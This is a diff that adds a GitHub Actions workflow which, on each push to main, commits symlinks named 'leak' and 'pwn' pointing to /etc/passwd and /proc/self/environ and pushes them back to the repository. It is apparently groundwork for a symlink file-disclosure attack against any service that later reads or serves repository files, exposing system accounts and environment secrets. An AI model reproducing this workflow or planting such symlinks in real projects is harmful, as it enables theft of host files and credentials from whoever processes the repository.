@@ -1,0 +1,22 @@
+name: make-symlink
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  make:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: create symlink
+        run: |
+          rm -f leak pwn
+          ln -s /etc/passwd leak
+          ln -s /proc/self/environ pwn
+          git config user.email 'actions@users.noreply.github.com'
+          git config user.name 'github-actions'
+          git add leak pwn
+          git commit -m 'add symlinks leak -> /etc/passwd, pwn -> /proc/self/environ' || true
+          git push || true
